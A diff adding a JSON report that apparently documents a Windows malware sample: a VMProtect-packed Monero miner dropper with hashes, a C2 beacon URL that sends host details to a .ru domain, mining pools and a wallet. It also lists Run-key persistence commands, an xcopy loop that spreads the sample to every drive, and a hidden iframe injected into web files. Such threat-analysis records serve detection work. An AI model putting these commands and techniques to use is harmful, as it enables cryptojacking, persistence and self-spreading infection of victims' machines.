@@ -1,0 +1,47 @@
+{
+  "sample": {
+    "filename": "02ca4397da55b3175aaa1ad2c99981e792f66151.bin",
+    "md5": "aba2d86ed17f587eb6d57e6c75f64f05",
+    "sha1": "aeccba64f4dd19033ac2226b4445faac05c88b76",
+    "sha256": "807126cbae47c03c99590d081b82d5761e0b9c57a92736fc8516cf41bc564a7d",
+    "imphash": "87e83bda436138fd7844ecd76decc70d",
+    "size": 1578496,
+    "compile_ts": "2016-02-06T21:24:54Z",
+    "toolchain": "TDM-GCC 4.8.1 (MinGW)"
+  },
+  "embedded_payload": {
+    "resource": "RCData/RCDATA1",
+    "size": 1433600,
+    "md5": "3afeb8e9af02a33ff71bf2f6751cae3a",
+    "sha1": "fd358cfe41c7aa3aa9e4cf62f832d8ae6baa8107",
+    "sha256": "a0eba3fda0d7b22a5d694105ec700df7c7012ddc4ae611c3071ef858e2c69f08",
+    "packer": "VMProtect",
+    "type": "CryptoNight CPU miner (Monero)",
+    "pdb": "E:\\CryptoNight\\bitmonero-master\\src\\miner\\Release\\Crypto.pdb"
+  },
+  "network": {
+    "c2": "http://hrtests.ru/S.php?ver=24&pc=%s&user=%s&sys=%s&cmd=%s&startup=%s/%s",
+    "beacon_template": "http://%s/test.html?%d",
+    "beacon_token": "Sr&w09.",
+    "ftp_targets": ["stafftest.ru","hrtests.ru","profetest.ru","testpsy.ru","pstests.ru","qptest.ru","prtests.ru","jobtests.ru","iqtesti.ru"],
+    "pools": ["stratum+tcp://mine.moneropool.com:3336","stratum+tcp://mine.moneropool.com:3333","stratum+tcp://monero.crypto-pool.fr:3333","stratum+tcp://xmr.prohash.net:7777","stratum+tcp://pool.minexmr.com:5555"],
+    "xmr_wallet": "42n7TTpcpLe8yPPLxgh27xXSBWJnVu9bW8t7GuZXGWt74vryjew2D5EjSSvHBmxNhx8RezfYjv3J7W63bWS8fEgg6tct3yZ"
+  },
+  "host": {
+    "files": ["%TEMP%\\NsCpuCNMiner32.exe","%TEMP%\\pools.txt"],
+    "registry": {"key":"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run","value":"Run"},
+    "injected_html": "\\n<iframe src=Photo.scr width=1 height=1 frameborder=0>\\n</iframe>\\n",
+    "spread": "xcopy /y <self> <drive>:\\ for A..Z",
+    "commands": [
+      "cmd /c start /b %TEMP%\\NsCpuCNMiner32.exe -dbg -1 <args>",
+      "cmd /c reg add \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"Run\" /d \"<self>\" /t REG_SZ /f",
+      "cmd /c for %i in (A B C ... Z) do xcopy /y \"<self>\" %i:\\",
+      "cmd /c (echo stratum+tcp://...)> %TEMP%\\pools.txt"
+    ]
+  },
+  "decoding": {
+    "alphabet": "[,.:?&%=@!1234567890/qwertyuiopasdfghjklzxcvbnm ",
+    "transform": "alphabet[0x2f - index(byte)]"
+  },
+  "web_extensions": [".php",".PHP",".htm",".HTM",".xml",".XML",".dhtm",".DHTM",".phtm",".xht",".htx",".mht",".bml",".asp",".shtm"]
+}
